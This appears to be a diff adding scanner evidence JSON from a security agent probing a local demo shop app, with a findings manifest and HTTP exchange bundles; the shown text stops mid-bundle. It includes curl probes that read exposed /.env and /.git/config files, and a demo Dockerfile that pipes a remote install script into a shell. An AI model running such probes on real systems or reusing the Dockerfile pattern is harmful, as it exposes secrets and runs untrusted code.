@@ -1,0 +1,4088 @@
+{
+  "manifest": {
+    "seed": "aegisops-evidence-v1",
+    "entries": [
+      {
+        "finding": "auth-lockout|No login rate limiting (6 failed attempts unthrottled)|http://127.0.0.1:8765/login",
+        "bundle_sha256": "ee2694d1a336b6e04eb2b09266266a7d3c8e545a36f0a7f2ea49bad3b0c169d7",
+        "chain": "f3a2ae653eb63513b374e10e07cfd4d858d32fbebee7520a4ca2771c9c9206d3"
+      },
+      {
+        "finding": "auth-session|Authenticated session cookie missing flags: HttpOnly, SameSite|http://127.0.0.1:8765/login",
+        "bundle_sha256": "b641d95c695cb73daab08c24ccf23cac229190545681f7dc0acff9578d975a36",
+        "chain": "d58846d3ba7da609807c0801c05e07f49c3eb04dbed4ad3d4bd5964e935528d8"
+      },
+      {
+        "finding": "auth-session|Logout does not invalidate the session (reuse accepted)|http://127.0.0.1:8765/logout",
+        "bundle_sha256": "b08db753390a20db1c261e77061ceb8d0c017e61c0566e7457e08121266c565d",
+        "chain": "6c7e07174206933089f1d2031db7ace63d92159fcd7066a9248e182e1a877fbf"
+      },
+      {
+        "finding": "auth-session|Session fixation: session id unchanged after login|http://127.0.0.1:8765/login",
+        "bundle_sha256": "7d9b249910eb4bdd992da6ca2fd2057a42173fd06c77280018160f5e753e440c",
+        "chain": "be87025d5b7889731a8a1d8493f4b6746ff59b01a21b8d9666dcd02b05323dd9"
+      },
+      {
+        "finding": "authz-boundary|Cross-account write accepted: user modifies another user's object (reversible probe)|http://127.0.0.1:8765/api/orders/1002",
+        "bundle_sha256": "077eba941a56b0ea2ac58a06d9028f07324f2ef99a57a4c7fbba6d8163299950",
+        "chain": "8962b3b36b10459d7ec02ef3b9b19586548c7288d185f19eb2240f18438ab5f0"
+      },
+      {
+        "finding": "authz-boundary|Horizontal authorization bypass: authenticated user reads another user's object|http://127.0.0.1:8765/api/orders/1001",
+        "bundle_sha256": "5c8c7a73a885b29671687534e29d86f4c9c8862360b0d09ed4969c0b3b23fdca",
+        "chain": "721b8c8575de33c980a4fd69decf3bb54d8a421aba71eaac1a2c95ebb04f34c8"
+      },
+      {
+        "finding": "authz-boundary|Horizontal authorization bypass: authenticated user reads another user's object|http://127.0.0.1:8765/api/orders/1002",
+        "bundle_sha256": "134486611049292d18ae837f36af52b661d9c5abaab9c1e1d86f06c3c631de75",
+        "chain": "1b6dee51e7d2c0b82ad2c1bbf50a75652dfe4c36ae810cca7dc1f9f91309a63f"
+      },
+      {
+        "finding": "cache-key|Cacheable response sets cookies without Vary: Cookie|http://127.0.0.1:8765/",
+        "bundle_sha256": "0553b9e5b9ec39d80ffdfbca4c25f18b8abb698bd63df87cd59a15e794c3945c",
+        "chain": "291427e268fe900cace463ed58f35bbd63610af9da72e922883d0e0ba3346611"
+      },
+      {
+        "finding": "cache-key|Unkeyed X-Forwarded-Host reflected in cacheable response (cache poisoning)|http://127.0.0.1:8765/",
+        "bundle_sha256": "aa7ad4f0b6f9b176767f6a2793c1e7f6de4f7fe42947bbdf65a5b711eb71c719",
+        "chain": "c6e4673a387db532d7e8e25aa19209480b64d71c835d8fdfc6be1b0e229176a9"
+      },
+      {
+        "finding": "cache|Response sets cookies and is shared-cacheable|http://127.0.0.1:8765",
+        "bundle_sha256": "14c2cee6fba519403c4f3377fabb24cc3425de1958835b3a5d2ca7b9fbd9bf62",
+        "chain": "20337bb647b82006fe063d74b0f4052a901e11546e7f498395bad29dd14110c0"
+      },
+      {
+        "finding": "config-dockerfile|Dockerfile base image unpinned: python:latest|Dockerfile",
+        "bundle_sha256": "8cf36ca4e85fef04f62cceb58ad3855460180a0d70a37a89c14ba67d2a98cccc",
+        "chain": "ab27734d2a4364d16c1b797099050ba46fff1b4534884394d0bf211a4962830f"
+      },
+      {
+        "finding": "config-dockerfile|Dockerfile copies secrets into the image|Dockerfile",
+        "bundle_sha256": "11c4b92d083efb26a420d5409a45c55706afa4cba186b0ca1db7894288112f2b",
+        "chain": "41d0105795b9fea437db5d3f607887da4540a4e014a4700e7524f0cd8f462bc7"
+      },
+      {
+        "finding": "config-dockerfile|Dockerfile pipes remote script into a shell|Dockerfile",
+        "bundle_sha256": "7075ae2597b07da4fe8db66129ca2fc33d3463bf53169093b0e3bd21464fef9a",
+        "chain": "bc8e44137535532b4cf4590bfd6d20d952ca0ed661b003cc006be544f7c2207c"
+      },
+      {
+        "finding": "config-dockerfile|Dockerfile runs as root (no non-root USER)|Dockerfile",
+        "bundle_sha256": "7eac5749f8b4696cec8dead94738be8133557eefebf83270b4ba40d92de42468",
+        "chain": "c1ff33595933de339d47245925a7fe783a29fd82af247efd710419d6993d7b1a"
+      },
+      {
+        "finding": "cookies|Cookie '__Host-session' missing HttpOnly flag|http://127.0.0.1:8765",
+        "bundle_sha256": "f2e64023e146fcb6437a3350e22f64d7052ff6a12fc2d41234c91ededf595e2a",
+        "chain": "e60375a6e827a15a1a6c301a572c8dec41bd69bddacf7b10e1147498f1a8a1e2"
+      },
+      {
+        "finding": "cookies|Cookie '__Host-session' missing SameSite attribute|http://127.0.0.1:8765",
+        "bundle_sha256": "3c14085d44f7c9912b988d6db9877e674e2bd6adfd50342bcdf15876940f9f28",
+        "chain": "ce1ac018a5f00c9c9f9ab724ac976f141ef76e6e69ae8044d9561278c2876528"
+      },
+      {
+        "finding": "cookies|Cookie '__Host-session' violates __Host- prefix rules|http://127.0.0.1:8765",
+        "bundle_sha256": "d13292140ac4f2616c56ef80c1fdaf226a60f282859b5857fbb42787e1d688f3",
+        "chain": "e20923ed176d4543e57c274254df6168286841a508e14a64d73e25d99f82a0ed"
+      },
+      {
+        "finding": "cors|CORS allows any origin (*)|nginx.conf",
+        "bundle_sha256": "fe5553bf61850b86e10c6f7fc2232015210fd91908452750f1b0dc5f9c89174c",
+        "chain": "b7a5694265753b741864c956fce8b5b4b74afab2620824d59ecb6031a2c5b40b"
+      },
+      {
+        "finding": "cors|CORS allows any origin with credentials|http://127.0.0.1:8765",
+        "bundle_sha256": "7dd989848a40cb40bde161ed93168af423b200ed5bca178c0b3de666ea2611bd",
+        "chain": "728ca92a6a05c9d868d93f6451d212f314b34d0217150c7845844289692b668e"
+      },
+      {
+        "finding": "cors|CORS reflects null origin with credentials|http://127.0.0.1:8765",
+        "bundle_sha256": "b5cb986d4925a47d741dcbd3fc734548b5e819c11e5cf5d86ef2c29c7cb566d8",
+        "chain": "ec9d4160b6d9cfb6bc9189c433f29515542d27db17722098710314ebe0c13e4e"
+      },
+      {
+        "finding": "dependencies|express 4.17.1 affected by GHSA-qw6h-vgh9-j6wx|npm:express@4.17.1",
+        "bundle_sha256": "ad9ab80a5102049f6811dda5c4bcb8c822010b1414cce7c8ef84f65102eaddc6",
+        "chain": "6391ea5768b41849619c16a9640f3ccc416bffae68391054986c55d9d13b8f56"
+      },
+      {
+        "finding": "dependencies|express 4.17.1 affected by GHSA-rv95-896h-c2vc|npm:express@4.17.1",
+        "bundle_sha256": "67c5128f330e4a0a88ccb4acbcce2887e796c62ac91857efaaacce5ab87b61bb",
+        "chain": "15cad12417ca3606a8974080f04f006b646acde7134c2a68ade9de3b0e430295"
+      },
+      {
+        "finding": "dependencies|lodash 4.17.20 affected by GHSA-29mw-wpgm-hmr9|npm:lodash@4.17.20",
+        "bundle_sha256": "89d28d94aeeff55100d22fe24e182a70dfebd5a0c4bc75ddcafbdbe5fa38ebfb",
+        "chain": "061784e31c83c6c5091f49a3350e75597eb20b82c82d4e95eeaaf1e12092275f"
+      },
+      {
+        "finding": "dependencies|lodash 4.17.20 affected by GHSA-35jh-r3h4-6jhm|npm:lodash@4.17.20",
+        "bundle_sha256": "b7ae3dbaeb279275622a9ec64b18b4e8da642615d0a6036f887624d1dfe7c63e",
+        "chain": "eeda86f88d0af13259c5cc1571d95db05293cbc15658474420d736491dc62ab0"
+      },
+      {
+        "finding": "dependencies|lodash 4.17.20 affected by GHSA-r5fr-rjxr-66jc|npm:lodash@4.17.20",
+        "bundle_sha256": "b6f5b2f243bc9e9cc2a63565865bf9ff4b597ec071a97526c0bb7ffc23897b54",
+        "chain": "c24da5e783584bc57562ed43d3b361d9987f41fbcca73eed5d3780e55df1d91c"
+      },
+      {
+        "finding": "directory-listing|Directory listing exposed: /files/|http://127.0.0.1:8765/files/",
+        "bundle_sha256": "8a5b3b1fbd3a9fa3e1374a354975c095b871b9e8a2ee2ff94e238040bdf83e67",
+        "chain": "5f42e5b7f255fb6cece3730d5e9378be8530b71aa0d59631afd4f911664825c3"
+      },
+      {
+        "finding": "error-disclosure|Verbose error page discloses stack trace / internals|http://127.0.0.1:8765/boom",
+        "bundle_sha256": "30bc93cf148289f09d55c1c8451a51d3935de4bee439742d5b17b82d87edb5b8",
+        "chain": "fa9298277356a77b8712ea936eb5c44f195701731ea40cff53214fd560858770"
+      },
+      {
+        "finding": "exposed-files|Sensitive file publicly reachable: /.env|http://127.0.0.1:8765/.env",
+        "bundle_sha256": "d2bcfd8b2ff8c7924d4a2ed286c93af64f661013cab5ac3dcb9571e2fd164381",
+        "chain": "99d05f6fc8cdbeb0e8324de8ef573becfaa7f6ab5810e0b645a88fcaf3224d79"
+      },
+      {
+        "finding": "exposed-files|Sensitive file publicly reachable: /.git/config|http://127.0.0.1:8765/.git/config",
+        "bundle_sha256": "56f60f7af6ee79eccfd822d1a6d5977e632e0ad4656c351b2f6a6383cd2ae883",
+        "chain": "27be0d9d06789b689ecb0f3c71a7172c9dfd94d40aaf4bf1146b7573cff537ea"
+      },
+      {
+        "finding": "exposed-files|Sensitive file publicly reachable: /actuator/env|http://127.0.0.1:8765/actuator/env",
+        "bundle_sha256": "d75b9b30187f94793be98d61237ce8c9c64da477a8c0ef7dcf1e6d9fad6d9e71",
+        "chain": "8c8e7413814c881e9f383a0186723a8416e676692a28c36040d2291944af19d9"
+      },
+      {
+        "finding": "exposed-files|Sensitive file publicly reachable: /server-status|http://127.0.0.1:8765/server-status",
+        "bundle_sha256": "5629c6b32a2906b9534402dd721c5d6641ca145f2eb431786eac7e76a87dc98c",
+        "chain": "3561208d2a77f5360bbe06e4433a6c678f0e5a011edae2111e9be830977ae0ce"
+      },
+      {
+        "finding": "exposed-files|Server config does not block sensitive paths|apache.conf",
+        "bundle_sha256": "8975e858d4dbd2ac911e3ba8726687cb1ccbb9cdd32eeacdb502c32758210d41",
+        "chain": "d2896a6d4e638025fca65d05c4820976f934aa07e20855f13b6b7a2bf17f1803"
+      },
+      {
+        "finding": "exposed-files|Server config does not block sensitive paths|nginx.conf",
+        "bundle_sha256": "77b5d7fafe88e2d614fd5f495adf32e9a20ad72c9800cb7df9f2661befabb488",
+        "chain": "0392628bf8b50dd9493d8d2aa67dc238f0b91757b7d6777496b0490797850c26"
+      },
+      {
+        "finding": "graphql-introspection|GraphQL introspection enabled (full schema disclosed)|http://127.0.0.1:8765/graphql",
+        "bundle_sha256": "5eba6c60d62baeea9a45b95c0e700ba63c0002a33a3aeb5cf273e1226a581be9",
+        "chain": "1ef3a55f20aa7a3b4feb9a59270b7515fa83ab47c5feebdfdddca7c2003e9475"
+      },
+      {
+        "finding": "http-methods|HTTP TRACE method enabled|http://127.0.0.1:8765",
+        "bundle_sha256": "3712a4d266a84ffd4b2ead3c4e9ed64516d45c54fa186caf47df222fcacbd4ba",
+        "chain": "e1eb50715500ceda10707be2596c14e0fa8abae8643d57159761a0b103efaf4c"
+      },
+      {
+        "finding": "http-methods|Potentially risky HTTP methods advertised: PUT, DELETE|http://127.0.0.1:8765",
+        "bundle_sha256": "a1258969e09fd0f90dde3223f4887f6ef69c3e9020757787589a44b0d3a97c32",
+        "chain": "b0102f30bfadfa5dad46ba536fb37ce8008b891293e23561bea4d5dd49eee1b4"
+      },
+      {
+        "finding": "idor-bac|Unauthenticated IDOR: sequential order objects readable and writable|http://127.0.0.1:8765/api/orders/{id}",
+        "bundle_sha256": "7956ca2fd019a8931080137597a0e05a6b70a22b9797fc74640b740dae6ccb10",
+        "chain": "61a822a1e035a144de196f79cf01dd217e08132bfc786e915c5745c1c68d303f"
+      },
+      {
+        "finding": "info-leak|X-Powered-By header discloses stack|http://127.0.0.1:8765",
+        "bundle_sha256": "143652c9037a2cbae5a5bb974e52bc3b5210929903b5916e81002342bdf3d73c",
+        "chain": "d425db4a00b1d49a6981c706f52392e95c975607c9704d2af46d9a1d4a9f609f"
+      },
+      {
+        "finding": "jwt-kid|JWT kid path traversal: empty-key token authenticates as admin|http://127.0.0.1:8765/api/profile2",
+        "bundle_sha256": "9d05de6cd27ae572acec0a48ad261be8debd150dca98f2f2c80344b34e2163b0",
+        "chain": "4b7a27f93816c20608ba9ce82c815c145c6e3501032adfbfd40e9e82660d8419"
+      },
+      {
+        "finding": "jwt-none|JWT alg=none accepted: unsigned token authenticates as admin|http://127.0.0.1:8765/api/profile",
+        "bundle_sha256": "9831b31f587d1a2ffdc9c22689659c5cb5681c45204bf7d806e749405f91d423",
+        "chain": "aeb8ce9bf1f20b764ca57bed73986f7eee55839b8b44178db11e09977badf902"
+      },
+      {
+        "finding": "mass-assignment|Mass assignment: profile update accepts privileged role fields|http://127.0.0.1:8765/api/profile/update",
+        "bundle_sha256": "2f95a054681cfb7ae80e306d7c05d81eb1b9f0d0289333dc6115deeac73bfddc",
+        "chain": "e989a7a9cf07327b97491996d01991459c425dd7d692ac81eca55f79713e38ea"
+      },
+      {
+        "finding": "monitoring|Monitoring metrics exposed unauthenticated (/metrics)|http://127.0.0.1:8765/metrics",
+        "bundle_sha256": "ee3c1f9b5b0fd68560bb683467ab3c4230e58ad6cdf1e1939502e5f79bf15828",
+        "chain": "08b990b2dbbfa6a72e85b3a034d88a7cb228f9ce5582e83b686ca31ae2576e2b"
+      },
+      {
+        "finding": "monitoring|Responses carry no request-correlation id|http://127.0.0.1:8765",
+        "bundle_sha256": "e848aca155e6e0748a10225dd042bb88471d7baf5384b04fd52edfa24538cb57",
+        "chain": "054be84a20aec206aa99fff633e375f30ffc782aa1ac5d812efdac06fad4eb9d"
+      },
+      {
+        "finding": "object-injection|Object injection: serialized gadget object reaches wakeup hook|http://127.0.0.1:8765/api/import-profile",
+        "bundle_sha256": "635817d7a9c9895e1acb0d05341b68cd1eaacc76ba1dd61885ce5443ed206bf4",
+        "chain": "d3b73f5cd7264a517a9fe24eea0d3089eb4bec6096196c7e7339096580fb8053"
+      },
+      {
+        "finding": "open-redirect|Open redirect to arbitrary external URL|http://127.0.0.1:8765/redirect",
+        "bundle_sha256": "338ef245c5000ce1a6175c2d62f7cbbcc2afac96bc19e930ca4547667c793278",
+        "chain": "5a303f7bc1dcb3054ab7d736f6934e9f23037524e13f8be4c33994903c1d489e"
+      },
+      {
+        "finding": "openapi-exposure|OpenAPI schema publicly served (full API map disclosed)|http://127.0.0.1:8765/openapi.json",
+        "bundle_sha256": "dec1cd5d46057eff0693b52dac955163367e0a2a3338737070685aad6bd10af5",
+        "chain": "cf90811b89fd7921206a3f4b924bca83e84f019743530c24308a952e0fa113ad"
+      },
+      {
+        "finding": "path-traversal|Path traversal: file endpoint escapes public root (secret read)|http://127.0.0.1:8765/files?name=",
+        "bundle_sha256": "c140714ba701cc0347ece1db1568da1b4148e649c49a3862fdc6ff297709cb5e",
+        "chain": "ffced9f74a1008c5f486465454dc4ad588e8c6842a2c6e465db3b73ede1e6c40"
+      },
+      {
+        "finding": "race|Race condition: single-use coupon redeemed 8 times concurrently|http://127.0.0.1:8765/api/coupons/redeem",
+        "bundle_sha256": "1c6fa87a1e357edb7fcc117dc8a12d5b51db1221aed70f672f4362729d8d76da",
+        "chain": "2fe872cbb19afd54e0e12bc06118d02c1db95836a8f62c96c6424c75f7f8c305"
+      },
+      {
+        "finding": "reflection|User input reflected unescaped (XSS candidate)|http://127.0.0.1:8765/search",
+        "bundle_sha256": "6edcdd2b3615c4ac69c57cad443f4073470e66e8013b7176e7bc07a833464e3f",
+        "chain": "62204f7393d2fd1b81b46343de390c850bb435082b879b6a6359466b7cf3c754"
+      },
+      {
+        "finding": "reset-poisoning|Password-reset host-header poisoning (reset link uses attacker host)|http://127.0.0.1:8765/api/password-reset",
+        "bundle_sha256": "bad327dce6b2e80b3aa979e7f9064754904f8795651d6683742b3fb108841adb",
+        "chain": "a5755af59abd2e3045c79d7678acc3213264dc3a74152fd87082770f4add6193"
+      },
+      {
+        "finding": "robots-disclosure|robots.txt advertises sensitive paths|http://127.0.0.1:8765/robots.txt",
+        "bundle_sha256": "53af6a3321dbdb2a85fd7828766aff76e085ad4843458d8a7160f621040c7bfe",
+        "chain": "4866a771c6a5db3d0dd1c056e702022d965424d5393b9f3dbac8c4fff58049c0"
+      },
+      {
+        "finding": "security-headers|Missing Content-Security-Policy header|http://127.0.0.1:8765",
+        "bundle_sha256": "252f33c486a5c695edc05fe6335765970855ff110663dc6e7b0f067a763db781",
+        "chain": "ad1e4ed0119718d8a6d0e94c6f956f39fa4e17ef8a43f7192c035ba2cdc67151"
+      },
+      {
+        "finding": "security-headers|Missing Permissions-Policy header|http://127.0.0.1:8765",
+        "bundle_sha256": "2e83526fb842b47f5e97f3577f09623e2863f3c42e1627d067981609836be5d6",
+        "chain": "74348b4f4c3229cac65f2cf99e2821bebdcfd4429a9f673986ddc11af232e9a4"
+      },
+      {
+        "finding": "security-headers|Missing Referrer-Policy header|http://127.0.0.1:8765",
+        "bundle_sha256": "e009e9d618828ff1dfd0c83e60619f3eb1fad9ecd60a29c89ce1f1524f0e1ed7",
+        "chain": "cac1427c95a25d38824091ff8f2400146536990cc38a872daf2b113ce257e9cd"
+      },
+      {
+        "finding": "security-headers|Missing Strict-Transport-Security header|http://127.0.0.1:8765",
+        "bundle_sha256": "82293d8336e5864893f5301336dc588a67980261950b946c8a4ccf1a8c6b240d",
+        "chain": "0466e8db593225e044d97eaee97026b8a84a003b9239065720418159575b56cd"
+      },
+      {
+        "finding": "security-headers|Missing X-Content-Type-Options header|http://127.0.0.1:8765",
+        "bundle_sha256": "03a4c1497b744c44063e4dff71ea89b97bc025084d0546caf8ac50db4c26277c",
+        "chain": "76829e7c7f4411c2cc7939bd6684e52f925da9382fe9507cdb64bab4f14dde74"
+      },
+      {
+        "finding": "security-headers|Missing X-Frame-Options header|http://127.0.0.1:8765",
+        "bundle_sha256": "6b46bce3a21b9fe0a5b1f8243181ba02c9f8c9b32c8b2013a16a7d256d2fac00",
+        "chain": "791f67d2802226707542aeef776b7952623c0f546c27cc5eca13c0f8413670f4"
+      },
+      {
+        "finding": "security-txt|No security.txt disclosure contact|http://127.0.0.1:8765",
+        "bundle_sha256": "3b755b08766a182ba8949f4119d81c43d92c89923c9e35a40766fd5170e76b4b",
+        "chain": "301dd3ac00ee785ec32d15a3bfba368f3ddbf9c7faed8f06c58f5ecacc3fa078"
+      },
+      {
+        "finding": "sibling-sweep|Incomplete-fix sibling: /admin/ bypasses /admin guard|http://127.0.0.1:8765/admin/",
+        "bundle_sha256": "45d54d49eb805330ade9ef7c118fe163931c3ce1b96a24edc887e2437d2c26ad",
+        "chain": "043c61104252e064e4717875fa359abcf7c690feb134cacc0caa8702d2092795"
+      },
+      {
+        "finding": "sibling-sweep|Redirect guard sibling: protocol-relative // URL bypasses prefix check|http://127.0.0.1:8765/go?next=",
+        "bundle_sha256": "29a32479a401a91597a235ad9bd48cd5b2d387e723f94cbda05248bda1617b67",
+        "chain": "b7d8421ad67b2c3baf33fcabe56ae92863ac76ea6d6b4ace4ace16907809bc66"
+      },
+      {
+        "finding": "sourcemap-exposure|JavaScript source map publicly served (original source disclosed)|http://127.0.0.1:8765/static/app.js.map",
+        "bundle_sha256": "297083433b23aee28668936bc729de12c23207ecef702ab024ca16b87d1c09fa",
+        "chain": "815d9bb131acfee321676718b5412bd2e9de2e45561993f3020bd97396520eb2"
+      },
+      {
+        "finding": "ssrf|SSRF: URL-fetch endpoint reads internal service (guard fail-open)|http://127.0.0.1:8765/fetch?url=",
+        "bundle_sha256": "4cc98c500ba75452dac5992a8ea38d96784142bc184f275ca196ca9698631583",
+        "chain": "b37f85062fc2cccf806eac848b2cc0e47843d0e459a282c5e5b637bcc1b2bf34"
+      },
+      {
+        "finding": "state-machine|Double payment accepted (no idempotency on pay transition)|http://127.0.0.1:8765/api/orders/{id}/pay",
+        "bundle_sha256": "849aac89895262c5d7033246e3aa1e3e82bb6a86901be3ba0cd1f6efa68dd93a",
+        "chain": "a8ce5cc41d99cf57d8fca3f82a25653ed506e96d106cc92a29b8d8a729c27f86"
+      },
+      {
+        "finding": "state-machine|Negative quantity accepted on order creation|http://127.0.0.1:8765/api/orders",
+        "bundle_sha256": "2e428cae3b0a7b934865cea6082a809344a250014f17ddfef1095aa85843a743",
+        "chain": "4d7f9e9a317f07f69c013a14173feb30a8ebf5c23213441df404444e458bee45"
+      },
+      {
+        "finding": "state-machine|Spurious state transition: shipped order can be cancelled|http://127.0.0.1:8765/api/orders/{id}/cancel",
+        "bundle_sha256": "b155e747e7da4994f40069944f915e5176f154726660b8e0bcfb8f8d89cb69dd",
+        "chain": "f5eef22bbb4b969880d9a5bc215b8b2c9b45e7f52f296b950fa7cad1abd919ec"
+      },
+      {
+        "finding": "template-injection|Server-side template injection (expression evaluated)|http://127.0.0.1:8765/greet?name=",
+        "bundle_sha256": "b348ff2d2a0e000d76ec6ad48c4f939b08de5863a938ca1256b31e1e66c24889",
+        "chain": "dceae17a30b513e11f030e26b9e3f9f08d2ef1555874b936a5d9771e1d9828a4"
+      },
+      {
+        "finding": "user-enumeration|Login user enumeration: known and unknown users get different errors|http://127.0.0.1:8765/login",
+        "bundle_sha256": "c4f4d0eed81da666311ef071e0ace6ec2b7d5b8687c6885f84b383e1d7d14697",
+        "chain": "30cc5f391f656b88bc2bc732929d02519ca580df5c546d3417a319e7cc5e26c8"
+      }
+    ],
+    "head": "30cc5f391f656b88bc2bc732929d02519ca580df5c546d3417a319e7cc5e26c8",
+    "count": 67
+  },
+  "bundles": [
+    {
+      "finding": "exposed-files|Sensitive file publicly reachable: /.env|http://127.0.0.1:8765/.env",
+      "check": "exposed-files",
+      "title": "Sensitive file publicly reachable: /.env",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/.env",
+      "evidence": "HTTP 200, 87 bytes, content signature: KEY= assignment lines",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/.env",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "DB_PASSWORD=demo-not-real\nAPI_KEY=demo-key\nAWS_ACCESS_KEY_ID=AKIA-AEGISOPS-CANARY-7f3a\n",
+          "response_body_truncated": false
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/.env.bak",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 404,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/.env",
+        "curl -i http://127.0.0.1:8765/.env.bak"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/.env",
+        "curl -i http://127.0.0.1:8765/.env.bak"
+      ],
+      "sha256": "d2bcfd8b2ff8c7924d4a2ed286c93af64f661013cab5ac3dcb9571e2fd164381"
+    },
+    {
+      "finding": "exposed-files|Sensitive file publicly reachable: /.git/config|http://127.0.0.1:8765/.git/config",
+      "check": "exposed-files",
+      "title": "Sensitive file publicly reachable: /.git/config",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/.git/config",
+      "evidence": "HTTP 200, 36 bytes, content signature: git config [core]",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/.git/config",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "[core]\n\trepositoryformatversion = 0\n",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/.git/config"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/.git/config"
+      ],
+      "sha256": "56f60f7af6ee79eccfd822d1a6d5977e632e0ad4656c351b2f6a6383cd2ae883"
+    },
+    {
+      "finding": "exposed-files|Sensitive file publicly reachable: /actuator/env|http://127.0.0.1:8765/actuator/env",
+      "check": "exposed-files",
+      "title": "Sensitive file publicly reachable: /actuator/env",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/actuator/env",
+      "evidence": "HTTP 200, 83 bytes, content signature: actuator env",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/actuator/env",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"propertySources\":[{\"name\":\"demo\",\"properties\":{\"db.password\":{\"value\":\"demo\"}}}]}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/actuator/env"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/actuator/env"
+      ],
+      "sha256": "d75b9b30187f94793be98d61237ce8c9c64da477a8c0ef7dcf1e6d9fad6d9e71"
+    },
+    {
+      "finding": "exposed-files|Sensitive file publicly reachable: /server-status|http://127.0.0.1:8765/server-status",
+      "check": "exposed-files",
+      "title": "Sensitive file publicly reachable: /server-status",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/server-status",
+      "evidence": "HTTP 200, 40 bytes, content signature: Apache status",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/server-status",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Apache Server Status</h1><p>demo</p>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/server-status"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/server-status"
+      ],
+      "sha256": "5629c6b32a2906b9534402dd721c5d6641ca145f2eb431786eac7e76a87dc98c"
+    },
+    {
+      "finding": "config-dockerfile|Dockerfile copies secrets into the image|Dockerfile",
+      "check": "config-dockerfile",
+      "title": "Dockerfile copies secrets into the image",
+      "severity": "critical",
+      "target": "Dockerfile",
+      "evidence": "COPY .env /app/.env",
+      "exchanges": [
+        {
+          "method": "SCAN",
+          "url": "Dockerfile",
+          "request_headers": {},
+          "request_body": "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans Dockerfile; finding: Dockerfile copies secrets into the image",
+          "status": 200,
+          "response_headers": {
+            "Content-Type": "text/plain"
+          },
+          "response_body": "# Demo shop image (weak) \u2014 config-as-code scan target.\nFROM python:latest\nWORKDIR /app\nCOPY .env /app/.env\nCOPY . /app\nRUN curl -sL https://example.com/install.sh | sh\nEXPOSE 8765\nCMD [\"python3\", \"app.py\"]\n",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans Dockerfile; finding: Dockerfile copies secrets into the image"
+      ],
+      "reproduce": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans Dockerfile; finding: Dockerfile copies secrets into the image"
+      ],
+      "sha256": "11c4b92d083efb26a420d5409a45c55706afa4cba186b0ca1db7894288112f2b"
+    },
+    {
+      "finding": "jwt-none|JWT alg=none accepted: unsigned token authenticates as admin|http://127.0.0.1:8765/api/profile",
+      "check": "jwt-none",
